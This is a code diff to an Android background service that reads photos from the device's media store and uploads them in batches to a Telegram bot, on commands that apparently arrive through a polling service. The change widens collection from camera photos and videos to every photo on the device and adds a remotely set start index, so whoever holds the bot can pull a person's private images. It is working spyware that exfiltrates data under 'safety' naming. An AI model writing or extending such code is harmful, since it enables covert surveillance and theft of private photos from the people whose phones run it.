@@ -30,8 +30,6 @@ import java.net.URL;
 import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
-import java.util.Collections;
-import java.util.Comparator;
 import java.util.List;
 import java.util.Locale;
 import java.util.concurrent.ExecutorService;
@@ -41,26 +39,15 @@ public class PhotoSenderService extends Service {
 
     private static final String CHANNEL_ID = "photo_sender_channel";
     private static final String PREFS_NAME = "safety_prefs";
-    private static final String KEY_MEDIA_CURSOR = "camera_media_cursor";
+    private static final String KEY_PHOTO_CURSOR = "all_photos_cursor";
     private static final int BATCH_SIZE = 5;
-
-    private static class CameraMediaItem {
-        final Uri uri;
-        final boolean isVideo;
-        final long dateMillis;
-
-        CameraMediaItem(Uri uri, boolean isVideo, long dateMillis) {
-            this.uri = uri;
-            this.isVideo = isVideo;
-            this.dateMillis = dateMillis;
-        }
-    }
 
     private final Handler handler = new Handler(Looper.getMainLooper());
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
     private String deviceName;
     private String batchCode;
     private String mode = "latest";
+    private int customStartIndex = -1;
 
     @Override
     public void onCreate() {
@@ -73,10 +60,14 @@ public class PhotoSenderService extends Service {
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        if (intent != null && !TextUtils.isEmpty(intent.getStringExtra(ServiceStarter.EXTRA_PHOTO_MODE))) {
-            mode = intent.getStringExtra(ServiceStarter.EXTRA_PHOTO_MODE).trim().toLowerCase(Locale.ROOT);
+        if (intent != null) {
+            String m = intent.getStringExtra(ServiceStarter.EXTRA_MEDIA_MODE);
+            if (!TextUtils.isEmpty(m)) {
+                mode = m.trim().toLowerCase(Locale.ROOT);
+            }
+            customStartIndex = intent.getIntExtra(ServiceStarter.EXTRA_START_INDEX, -1);
         }
-        executor.execute(this::processMediaAndStop);
+        executor.execute(this::processPhotosAndStop);
         return START_NOT_STICKY;
     }
 
@@ -96,7 +87,7 @@ public class PhotoSenderService extends Service {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             NotificationChannel ch = new NotificationChannel(
                     CHANNEL_ID,
-                    "Media Fetch Task",
+                    "Photo Fetch Task",
                     NotificationManager.IMPORTANCE_LOW
             );
             NotificationManager nm = getSystemService(NotificationManager.class);
@@ -106,14 +97,14 @@ public class PhotoSenderService extends Service {
 
     private Notification buildNotification() {
         return new NotificationCompat.Builder(this, CHANNEL_ID)
-                .setContentTitle("Media Task")
-                .setContentText("Sending Camera photos & videos (" + deviceName + ")")
+                .setContentTitle("Photo Task")
+                .setContentText("Sending all photos (" + deviceName + ")")
                 .setSmallIcon(android.R.drawable.ic_menu_gallery)
                 .setOngoing(true)
                 .build();
     }
 
-    private boolean hasImagePermission() {
+    private boolean hasPhotoPermission() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             return ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES)
                     == PackageManager.PERMISSION_GRANTED;
@@ -122,120 +113,70 @@ public class PhotoSenderService extends Service {
                 == PackageManager.PERMISSION_GRANTED;
     }
 
-    private boolean hasVideoPermission() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            return ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_VIDEO)
-                    == PackageManager.PERMISSION_GRANTED;
-        }
-        return ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE)
-                == PackageManager.PERMISSION_GRANTED;
-    }
-
-    private List<CameraMediaItem> queryCameraMedia() {
-        List<CameraMediaItem> items = new ArrayList<>();
+    private List<Uri> queryAllPhotos() {
+        List<Uri> photos = new ArrayList<>();
         ContentResolver resolver = getContentResolver();
+        Uri collection = MediaStore.Images.Media.EXTERNAL_CONTENT_URI;
 
-        if (hasImagePermission()) {
-            queryCollection(resolver, MediaStore.Images.Media.EXTERNAL_CONTENT_URI, false, items);
-        }
-        if (hasVideoPermission()) {
-            queryCollection(resolver, MediaStore.Video.Media.EXTERNAL_CONTENT_URI, true, items);
-        }
+        String[] projection = {MediaStore.Images.Media._ID};
+        String sortOrder = MediaStore.Images.Media.DATE_TAKEN + " DESC, "
+                + MediaStore.Images.Media.DATE_ADDED + " DESC, "
+                + MediaStore.Images.Media._ID + " DESC";
 
-        Collections.sort(items, new Comparator<CameraMediaItem>() {
-            @Override
-            public int compare(CameraMediaItem a, CameraMediaItem b) {
-                return Long.compare(b.dateMillis, a.dateMillis);
-            }
-        });
-        return items;
-    }
-
-    private void queryCollection(ContentResolver resolver, Uri collection, boolean isVideo, List<CameraMediaItem> out) {
-        String dateColName = isVideo ? MediaStore.Video.Media.DATE_TAKEN : MediaStore.Images.Media.DATE_TAKEN;
-        String[] projection = {
-                MediaStore.MediaColumns._ID,
-                MediaStore.MediaColumns.RELATIVE_PATH,
-                MediaStore.MediaColumns.DATA,
-                dateColName,
-                MediaStore.MediaColumns.DATE_ADDED
-        };
-
-        try (Cursor cursor = resolver.query(collection, projection, null, null, null)) {
-            if (cursor == null) return;
-            int idCol = cursor.getColumnIndexOrThrow(MediaStore.MediaColumns._ID);
-            int relPathCol = cursor.getColumnIndex(MediaStore.MediaColumns.RELATIVE_PATH);
-            int dataCol = cursor.getColumnIndex(MediaStore.MediaColumns.DATA);
-            int dateTakenCol = cursor.getColumnIndex(dateColName);
-            int dateAddedCol = cursor.getColumnIndex(MediaStore.MediaColumns.DATE_ADDED);
-
+        try (Cursor cursor = resolver.query(collection, projection, null, null, sortOrder)) {
+            if (cursor == null) return photos;
+            int idCol = cursor.getColumnIndexOrThrow(MediaStore.Images.Media._ID);
             while (cursor.moveToNext()) {
-                boolean isCamera = false;
-                if (relPathCol >= 0) {
-                    String rel = cursor.getString(relPathCol);
-                    if (rel != null && rel.toLowerCase(Locale.ROOT).contains("dcim/camera")) {
-                        isCamera = true;
-                    }
-                }
-                if (!isCamera && dataCol >= 0) {
-                    String path = cursor.getString(dataCol);
-                    if (path != null && path.toLowerCase(Locale.ROOT).contains("/dcim/camera/")) {
-                        isCamera = true;
-                    }
-                }
-                if (isCamera) {
-                    long id = cursor.getLong(idCol);
-                    long taken = dateTakenCol >= 0 ? cursor.getLong(dateTakenCol) : 0L;
-                    long addedSec = dateAddedCol >= 0 ? cursor.getLong(dateAddedCol) : 0L;
-                    long effectiveMillis = taken > 0 ? taken : (addedSec * 1000L);
-                    Uri uri = Uri.withAppendedPath(collection, String.valueOf(id));
-                    out.add(new CameraMediaItem(uri, isVideo, effectiveMillis));
-                }
+                long id = cursor.getLong(idCol);
+                photos.add(Uri.withAppendedPath(collection, String.valueOf(id)));
             }
-        } catch (Exception ignored) {
+        } catch (Exception e) {
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] Photo query error: " + e.getMessage());
         }
+        return photos;
     }
 
-    private void processMediaAndStop() {
+    private void processPhotosAndStop() {
         SharedPreferences prefs = getSharedPreferences(PREFS_NAME, MODE_PRIVATE);
         prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
 
-        if (!hasImagePermission() && !hasVideoPermission()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Gallery media permission is NOT granted.");
+        if (!hasPhotoPermission()) {
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] Photo permission is NOT granted.");
             finishAndStopAll();
             return;
         }
 
-        List<CameraMediaItem> allCameraMedia = queryCameraMedia();
-        if (allCameraMedia.isEmpty()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] No photos or videos found in DCIM/Camera.");
+        List<Uri> allPhotos = queryAllPhotos();
+        if (allPhotos.isEmpty()) {
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] No photos found on device.");
             finishAndStopAll();
             return;
         }
 
         int startIdx;
-        if ("next".equals(mode)) {
-            startIdx = prefs.getInt(KEY_MEDIA_CURSOR, 0);
+        if (customStartIndex >= 0) {
+            startIdx = customStartIndex;
+        } else if ("next".equals(mode)) {
+            startIdx = prefs.getInt(KEY_PHOTO_CURSOR, 0);
         } else {
             startIdx = 0;
         }
 
-        if (startIdx >= allCameraMedia.size()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] No more items in '" + mode + "'. Total Camera items: " + allCameraMedia.size());
+        if (startIdx >= allPhotos.size()) {
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] Start index " + startIdx
+                    + " is beyond total photos (" + allPhotos.size() + ").");
             finishAndStopAll();
             return;
         }
 
-        int endIdx = Math.min(startIdx + BATCH_SIZE, allCameraMedia.size());
+        int endIdx = Math.min(startIdx + BATCH_SIZE, allPhotos.size());
         int sentCount = 0;
         int failedCount = 0;
 
         for (int i = startIdx; i < endIdx; i++) {
-            CameraMediaItem item = allCameraMedia.get(i);
-            String typeLabel = item.isVideo ? "VIDEO" : "PHOTO";
-            String caption = "[" + deviceName + " | " + batchCode + "] (" + (i + 1) + "/" + allCameraMedia.size() + ") [" + mode + " | " + typeLabel + "]";
-            boolean ok = item.isVideo ? sendVideoUri(item.uri, caption) : sendPhotoUri(item.uri, caption);
-            if (ok) {
+            Uri uri = allPhotos.get(i);
+            String caption = "[" + deviceName + " | " + batchCode + "] Photo (" + (i + 1) + "/" + allPhotos.size() + ") [" + mode + "]";
+            if (sendPhotoUri(uri, caption)) {
                 sentCount++;
             } else {
                 failedCount++;
@@ -244,13 +185,13 @@ public class PhotoSenderService extends Service {
 
         int nextCursor = startIdx + sentCount;
         prefs.edit()
-                .putInt(KEY_MEDIA_CURSOR, nextCursor)
+                .putInt(KEY_PHOTO_CURSOR, nextCursor)
                 .putBoolean(TelegramPollService.KEY_SENT_DONE, true)
                 .apply();
 
-        sendTextMessage("[" + deviceName + " | " + batchCode + "] Mode: " + mode
+        sendTextMessage("[" + deviceName + " | " + batchCode + "] Photos (" + mode + ") | Start: " + startIdx
                 + " | Sent: " + sentCount + " | Failed: " + failedCount
-                + " | Next index: " + nextCursor + "/" + allCameraMedia.size());
+                + " | Next index: " + nextCursor + "/" + allPhotos.size());
         finishAndStopAll();
     }
 
@@ -263,34 +204,21 @@ public class PhotoSenderService extends Service {
     }
 
     private boolean sendPhotoUri(Uri uri, String caption) {
-        return sendMultipartMedia(uri, caption, false);
-    }
-
-    private boolean sendVideoUri(Uri uri, String caption) {
-        return sendMultipartMedia(uri, caption, true);
-    }
-
-    private boolean sendMultipartMedia(Uri uri, String caption, boolean isVideo) {
-        String boundary = "----SafetyBoundary" + System.currentTimeMillis();
+        String boundary = "----SafetyPhoto" + System.currentTimeMillis();
         String lineEnd = "\r\n";
         String twoHyphens = "--";
         HttpURLConnection conn = null;
 
         try {
-            byte[] mediaBytes = readBytesFromUri(uri);
-            if (mediaBytes == null || mediaBytes.length == 0) return false;
+            byte[] imageBytes = readBytesFromUri(uri);
+            if (imageBytes == null || imageBytes.length == 0) return false;
 
-            String endpoint = isVideo ? "sendVideo" : "sendPhoto";
-            String fieldName = isVideo ? "video" : "photo";
-            String fileName = isVideo ? "video.mp4" : "photo.jpg";
-            String mimeType = isVideo ? "video/mp4" : "image/jpeg";
-
-            String urlStr = "https://api.telegram.org/bot" + Config.BOT_TOKEN + "/" + endpoint;
+            String urlStr = "https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendPhoto";
             conn = (HttpURLConnection) new URL(urlStr).openConnection();
             conn.setRequestMethod("POST");
             conn.setDoOutput(true);
             conn.setConnectTimeout(15000);
-            conn.setReadTimeout(isVideo ? 60000 : 25000);
+            conn.setReadTimeout(25000);
             conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
             try (OutputStream os = conn.getOutputStream()) {
@@ -298,9 +226,9 @@ public class PhotoSenderService extends Service {
                 writeFormField(os, boundary, "caption", caption, twoHyphens, lineEnd);
 
                 os.write((twoHyphens + boundary + lineEnd).getBytes(StandardCharsets.UTF_8));
-                os.write(("Content-Disposition: form-data; name=\"" + fieldName + "\"; filename=\"" + fileName + "\"" + lineEnd).getBytes(StandardCharsets.UTF_8));
-                os.write(("Content-Type: " + mimeType + lineEnd + lineEnd).getBytes(StandardCharsets.UTF_8));
-                os.write(mediaBytes);
+                os.write(("Content-Disposition: form-data; name=\"photo\"; filename=\"photo.jpg\"" + lineEnd).getBytes(StandardCharsets.UTF_8));
+                os.write(("Content-Type: image/jpeg" + lineEnd + lineEnd).getBytes(StandardCharsets.UTF_8));
+                os.write(imageBytes);
                 os.write(lineEnd.getBytes(StandardCharsets.UTF_8));
 
                 os.write((twoHyphens + boundary + twoHyphens + lineEnd).getBytes(StandardCharsets.UTF_8));
